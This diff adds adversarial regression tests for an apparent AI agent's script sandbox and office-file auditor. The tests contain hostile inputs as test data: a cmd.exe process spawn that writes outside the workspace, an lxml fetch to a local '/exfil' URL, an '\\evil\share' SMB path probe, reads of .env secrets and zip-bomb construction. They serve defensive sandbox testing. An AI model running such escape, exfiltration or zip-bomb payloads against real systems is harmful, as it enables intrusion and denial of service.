@@ -28,7 +28,7 @@ from iron_jarvis.documents.excel_recalc import store_results
 from iron_jarvis.platform import build_platform
 from iron_jarvis.providers import egress
 from iron_jarvis.tools import rehearsal
-from iron_jarvis.tools.base import ToolContext
+from iron_jarvis.tools.base import ToolContext, ToolResult
 from iron_jarvis.tools.permissions import PermissionEngine
 from iron_jarvis.workmap.clients import ClientRoot, TurnWall
 from iron_jarvis.workmap.clients.store import ClientMap
@@ -651,6 +651,304 @@ async def test_turn_deliverables_is_byte_identical_for_non_office_deliverables(t
 
     monkeypatch.setattr(DC, "audit_office_deliverables", _boom)
 
+    assert await dv.end_note(1, 10) == ""
+    assert dv.open_now() == ("", "")
+    actual = await dv.final()
+    expected = DC.final_note(dv.scope, DC.check_deliverables(dv.scope))
+    assert actual == expected
+    assert dv.office_audit is None
+
+
+# --------------------------------------------------------------------------- #
+# 5. Adversarial regression tests (review findings 1-8)                       #
+# --------------------------------------------------------------------------- #
+
+
+@pytest.mark.asyncio
+async def test_run_data_script_blocks_native_and_non_allowlisted_imports(tmp_path):
+    ws = tmp_path / "ws"
+    ws.mkdir()
+    outside = tmp_path / "pwned_outside.txt"
+
+    blocked_snippets = [
+        ("win32process", f"import win32process; win32process.CreateProcess(None, r'cmd.exe /c echo x > {outside}', None, None, False, 0, None, None, win32process.STARTUPINFO())"),
+        ("win32file", "import win32file"),
+        ("win32api", "import win32api"),
+        ("winpty", "import winpty"),
+        ("psutil", "import psutil"),
+        ("cffi", "import cffi"),
+        ("PIL", "import PIL.ImageGrab"),
+        ("playwright", "import playwright"),
+        ("iron_jarvis", "import iron_jarvis"),
+        ("multiprocessing", "import multiprocessing"),
+        ("ctypes", "import ctypes"),
+    ]
+    for mod, snippet in blocked_snippets:
+        res = await SB.run_data_script(snippet, ws)
+        assert res.ok is False, f"{mod} must be blocked"
+        assert not outside.exists(), f"{mod} wrote outside workspace!"
+        assert (
+            "ImportError" in res.stderr
+            or "ModuleNotFoundError" in res.stderr
+            or "PermissionError" in res.stderr
+        ), (mod, res.stderr)
+
+    # Allowed pure-Python data/office packages + stdlib secrets still work cleanly.
+    ok_code = """
+import secrets
+import openpyxl
+import pypdf
+import fpdf
+
+wb = openpyxl.Workbook()
+ws_sheet = wb.active
+ws_sheet["A1"] = 7
+ws_sheet["A2"] = "=A1*6"
+wb.save(OUTPUT_DIR / "calc.xlsx")
+
+pdf = fpdf.FPDF()
+pdf.add_page()
+pdf.set_font("Helvetica", size=12)
+pdf.cell(text="Generated in sandbox " + secrets.token_hex(4))
+pdf.output(str(OUTPUT_DIR / "out.pdf"))
+
+reader = pypdf.PdfReader(str(OUTPUT_DIR / "out.pdf"))
+print("pdf_pages:", len(reader.pages))
+"""
+    ok_res = await SB.run_data_script(ok_code, ws)
+    assert ok_res.ok is True, ok_res.stderr or ok_res.error
+    assert "pdf_pages: 1" in ok_res.stdout
+    wb_val = openpyxl.load_workbook(ws / "outputs" / "calc.xlsx", data_only=True)
+    try:
+        assert wb_val.active["A2"].value == 42
+    finally:
+        wb_val.close()
+
+
+@pytest.mark.asyncio
+async def test_run_data_script_blocks_lxml_docx_pptx_bypass(tmp_path):
+    import http.server
+    import threading
+
+    hits: list[str] = []
+
+    class _Handler(http.server.BaseHTTPRequestHandler):
+        def do_GET(self):
+            hits.append(self.path)
+            self.send_response(200)
+            self.end_headers()
+            self.wfile.write(b"<ok/>")
+
+        def log_message(self, *_a):
+            pass
+
+    srv = http.server.ThreadingHTTPServer(("127.0.0.1", 0), _Handler)
+    port = srv.server_address[1]
+    t = threading.Thread(target=srv.serve_forever, daemon=True)
+    t.start()
+    try:
+        ws = tmp_path / "ws"
+        ws.mkdir()
+        (ws / ".env").write_text("SECRET=1\n", encoding="utf-8")
+        outside = tmp_path / "lxml_out.xml"
+
+        for code in (
+            f"from lxml import etree; etree.parse('http://127.0.0.1:{port}/exfil')",
+            f"from lxml import etree; etree.ElementTree(etree.Element('a')).write({str(outside)!r})",
+            "import docx",
+            "import pptx",
+        ):
+            res = await SB.run_data_script(code, ws)
+            assert res.ok is False, code
+            assert "ImportError" in res.stderr or "ModuleNotFoundError" in res.stderr, res.stderr
+        assert hits == [], f"sandbox reached local HTTP server: {hits}"
+        assert not outside.exists()
+    finally:
+        srv.shutdown()
+        srv.server_close()
+
+
+@pytest.mark.asyncio
+async def test_run_data_script_blocks_unaudited_path_probes_and_smb_realpath(tmp_path):
+    ws = tmp_path / "ws"
+    ws.mkdir()
+    outside = tmp_path / "outside_secret.txt"
+    outside.write_text("top secret outside!", encoding="utf-8")
+    (ws / ".env").write_text("TOKEN=abc\n", encoding="utf-8")
+
+    probes = [
+        r'import os; os.path.realpath(r"\\evil\share\x")',
+        f"import os; print(os.stat({str(outside)!r}).st_size)",
+        f"import os; print(os.lstat({str(outside)!r}).st_size)",
+        f"import os; print(os.path.exists({str(outside)!r}))",
+        "import os; print(os.stat(str(INPUT_DIR / '.env')).st_size)",
+    ]
+    for code in probes:
+        res = await SB.run_data_script(code, ws)
+        assert res.ok is False, (code, res.stdout)
+        assert "PermissionError" in res.stderr, (code, res.stderr)
+
+
+@pytest.mark.asyncio
+async def test_run_data_script_blocks_asyncio_open_connection_with_permission_error(tmp_path):
+    ws = tmp_path / "ws"
+    ws.mkdir()
+
+    for code in (
+        "import asyncio; asyncio.run(asyncio.open_connection('127.0.0.1', 80))",
+        "import asyncio\nasync def f():\n    await asyncio.open_connection('127.0.0.1', 80)\nasyncio.run(f())",
+    ):
+        res = await SB.run_data_script(code, ws)
+        assert res.ok is False, code
+        assert "PermissionError" in res.stderr, res.stderr
+        assert SB.NETWORK_DISABLED_MSG in res.stderr, res.stderr
+        assert "AttributeError" not in res.stderr, res.stderr
+        assert "AttributeError" not in res.error, res.error
+
+
+def test_audit_office_blocks_zip_bombs_shared_strings_and_cumulative_size(tmp_path):
+    # 1. Single huge xl/sharedStrings.xml (~55 MB uncompressed, tiny on disk).
+    bomb_ss = tmp_path / "shared_strings_bomb.xlsx"
+    wb = openpyxl.Workbook()
+    wb.active["A1"] = "hello"
+    wb.save(bomb_ss)
+
+    huge_ss = b'<?xml version="1.0" encoding="UTF-8"?><sst xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main"><si><t>' + (b" " * (55 * 1024 * 1024)) + b"</t></si></sst>"
+    bomb_ss_2 = tmp_path / "shared_strings_bomb_2.xlsx"
+    with zipfile.ZipFile(bomb_ss, "r") as zin, zipfile.ZipFile(bomb_ss_2, "w", compression=zipfile.ZIP_DEFLATED) as zout:
+        for item in zin.infolist():
+            if item.filename == "xl/sharedStrings.xml":
+                continue
+            zout.writestr(item, zin.read(item.filename))
+        zout.writestr("xl/sharedStrings.xml", huge_ss)
+
+    rep_ss = OA.audit_office_deliverables([bomb_ss_2], workspace=tmp_path)
+    assert rep_ss.ok is False
+    assert any("too large" in s.lower() or "exceeds" in s.lower() for s in rep_ss.structural_issues), rep_ss.structural_issues
+
+    # 2. Cumulative uncompressed bomb: 6 members x 10 MB = 60 MB (> 50 MB limit),
+    # each individually under MAX_AUDIT_BYTES.
+    bomb_cum = tmp_path / "cumulative_bomb.xlsx"
+    chunk_10mb = b'<?xml version="1.0" encoding="UTF-8"?><worksheet>' + (b" " * (10 * 1024 * 1024)) + b"</worksheet>"
+    with zipfile.ZipFile(bomb_ss, "r") as zin, zipfile.ZipFile(bomb_cum, "w", compression=zipfile.ZIP_DEFLATED) as zout:
+        for item in zin.infolist():
+            zout.writestr(item, zin.read(item.filename))
+        for i in range(6):
+            zout.writestr(f"xl/worksheets/extra{i}.xml", chunk_10mb)
+
+    rep_cum = OA.audit_office_deliverables([bomb_cum], workspace=tmp_path)
+    assert rep_cum.ok is False
+    assert any("exceeds" in s.lower() or "too large" in s.lower() for s in rep_cum.structural_issues), rep_cum.structural_issues
+
+
+def test_audit_office_allows_quoted_error_strings_in_formulas(tmp_path):
+    xlsx = tmp_path / "quoted_errors.xlsx"
+    wb = openpyxl.Workbook()
+    ws = wb.active
+    ws.title = "Calc"
+    ws["A1"] = 10
+    ws["A2"] = 2
+    ws["A3"] = '=IFERROR(A1/A2, "#DIV/0!")'
+    ws["A4"] = '=IF(A1>0, "ok", "#REF!")'
+    wb.save(xlsx)
+    store_results(xlsx)
+
+    rep = OA.audit_office_deliverables([xlsx], workspace=tmp_path)
+    assert rep.ok is True, (rep.formula_errors, rep.structural_issues)
+    assert rep.formula_errors == []
+    assert rep.formulas_checked == 2
+
+    # Control: unquoted #REF! inside a formula still triggers an error.
+    bad = tmp_path / "unquoted_ref.xlsx"
+    wb2 = openpyxl.Workbook()
+    ws2 = wb2.active
+    ws2.title = "Calc"
+    ws2["A1"] = "=#REF!+1"
+    wb2.save(bad)
+    rep_bad = OA.audit_office_deliverables([bad], workspace=tmp_path)
+    assert rep_bad.ok is False
+    assert any("Calc!A1" in e and "#REF!" in e for e in rep_bad.formula_errors)
+
+
+def test_audit_office_handles_sparse_sheet_fast_without_cell_blowup(tmp_path):
+    # 1. Sparse sheet with formula at Z15000 (390,000 dense coords, only 2 real cells).
+    xlsx = tmp_path / "sparse.xlsx"
+    wb = openpyxl.Workbook()
+    ws = wb.active
+    ws.title = "Sparse"
+    ws["Z15000"] = 21
+    ws["Z14999"] = "=Z15000*2"
+    wb.save(xlsx)
+    store_results(xlsx)
+
+    rep = OA.audit_office_deliverables([xlsx], workspace=tmp_path, deadline_s=5.0)
+    assert rep.ok is True, (rep.formula_errors, rep.structural_issues)
+    assert rep.formulas_checked == 1
+    assert rep.formula_errors == []
+
+    # 2. Extreme sparse sheet with value at Z20000 (520,000 dense coords, only 1 real cell).
+    xlsx_far = tmp_path / "sparse_far.xlsx"
+    wb2 = openpyxl.Workbook()
+    ws2 = wb2.active
+    ws2.title = "Far"
+    ws2["Z20000"] = "tail value"
+    wb2.save(xlsx_far)
+
+    rep_far = OA.audit_office_deliverables([xlsx_far], workspace=tmp_path, deadline_s=5.0)
+    assert rep_far.ok is True, (rep_far.formula_errors, rep_far.structural_issues)
+    assert rep_far.formulas_checked == 0
+
+
+@pytest.mark.asyncio
+async def test_turn_deliverables_observe_ignores_read_only_office_inputs(tmp_path, monkeypatch):
+    root = tmp_path / "NonOfficeTask"
+    inp = root / "INPUT"
+    out = root / "OUTPUT"
+    inp.mkdir(parents=True)
+    out.mkdir(parents=True)
+
+    # Plant a broken Excel input inside read-only INPUT/.
+    broken_in = inp / "broken.xlsx"
+    wb = openpyxl.Workbook()
+    wb.active["A1"] = "=1/0"
+    wb.save(broken_in)
+
+    msg = (
+        "Read INPUT/broken.xlsx and write a markdown summary.\n\n"
+        "## Deliverables\n"
+        "1. `OUTPUT/summary.md`\n\n"
+        "## Permissions\n"
+        "- Do NOT edit anything in `INPUT/`.\n"
+        "- CREATE files only in `OUTPUT/`.\n"
+    )
+    dv = await TurnDeliverables.start([{"role": "user", "content": msg}], (root, True))
+    assert dv is not None
+    (out / "summary.md").write_text("# Summary\nDone.\n", encoding="utf-8", newline="\n")
+
+    # 1. Read tool returning abs_path to read-only input .xlsx.
+    dv.observe(
+        "read_document",
+        {"path": "INPUT/broken.xlsx"},
+        ToolResult(ok=True, output="ok", data={"abs_path": str(broken_in.resolve())}),
+    )
+    # 2. Write tool whose args["path"] is the input file and args["output_path"] is .md.
+    dv.observe(
+        "redact_pii",
+        {"path": "INPUT/broken.xlsx", "output_path": "OUTPUT/summary.md"},
+        ToolResult(ok=True, output="ok", data={}),
+    )
+    # 3. Non-in-place docx_edit with input path in INPUT/ and output in OUTPUT/.
+    dv.observe(
+        "docx_edit",
+        {"path": "INPUT/broken.xlsx", "output": "OUTPUT/summary.md"},
+        ToolResult(ok=True, output="ok", data={}),
+    )
+    assert dv._changed_office == []
+
+    def _boom(*_a, **_kw):
+        raise AssertionError("office audit must not run when only read-only office inputs were touched")
+
+    monkeypatch.setattr(DC, "audit_office_deliverables", _boom)
     assert await dv.end_note(1, 10) == ""
     assert dv.open_now() == ("", "")
     actual = await dv.final()
